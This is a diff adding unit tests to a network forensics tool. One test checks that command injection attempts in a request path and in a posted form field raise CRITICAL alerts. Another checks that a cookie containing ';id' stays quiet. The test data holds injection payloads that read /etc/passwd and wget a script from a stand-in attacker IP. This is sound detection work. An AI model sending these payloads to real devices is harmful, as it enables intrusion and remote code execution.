@@ -393,6 +393,22 @@ class TestAttacksStillAlert(unittest.TestCase):
                           if d['data_type'] == 'Suspicious User Agent'],
                          [('CRITICAL', 'nikto'), ('CRITICAL', 'dirbuster')])
 
+    def test_a_command_injection_in_a_request(self):
+        """Read in the request target and a posted form's fields, not the headers."""
+        from src.forensics import NetworkForensics
+        f = NetworkForensics()
+        form = b'ping_ip=127.0.0.1;wget+http://203.0.113.9/x.sh'
+        for i, request in enumerate((
+                http_get(NAS, '/ping?host=127.0.0.1;cat+/etc/passwd', 'curl/8.5.0'),
+                (f'POST /apply.cgi HTTP/1.1\r\nHost: {NAS}\r\nUser-Agent: curl/8.5.0\r\n'
+                 'Content-Type: application/x-www-form-urlencoded\r\n'
+                 f'Content-Length: {len(form)}\r\n\r\n').encode() + form)):
+            f.analyze_packet(tcp(f'192.168.10.{70 + i}', 50000, NAS, 80, request,
+                                 server=80, ts=T0 + i))
+        self.assertEqual([(d['risk'], d['evidence']['matched']) for d in f.sensitive_data
+                          if d['data_type'] == 'HTTP Attack Pattern'],
+                         [('CRITICAL', 'Command injection attempt')] * 2)
+
     def test_automation_after_the_browsers_own_job(self):
         from src.forensics import NetworkForensics
         f = NetworkForensics()
@@ -786,6 +802,18 @@ class TestFalseAlarmsStayQuiet(unittest.TestCase):
                                  http_get('cdn.example.com', '/', agent), server=80, ts=T0 + i))
         self.assertEqual([d for d in f.sensitive_data
                           if d['data_type'] == 'Suspicious User Agent'], [])
+
+    def test_a_cookie_with_no_space_after_its_semicolon(self):
+        """Found by the whole-program review, not seen on the network: ";id" in
+        "Cookie: lang=en;id=42" was a CRITICAL command injection."""
+        from src.forensics import NetworkForensics
+        f = NetworkForensics()
+        request = ('GET /index.html HTTP/1.1\r\nHost: shop.example.com\r\n'
+                   'User-Agent: Mozilla/5.0 (X11; Linux x86_64)\r\n'
+                   'Cookie: lang=en;id=42\r\n\r\n').encode()
+        f.analyze_packet(tcp(PC, 50000, SITE, 80, request, server=80))
+        self.assertEqual([d for d in f.sensitive_data
+                          if d['data_type'] == 'HTTP Attack Pattern'], [])
 
     def test_tailscale_timing_its_relay_servers(self):
         """160 HIGH "ICMP Flood" alerts on 11-10: 29 relays, a few pings a second each."""
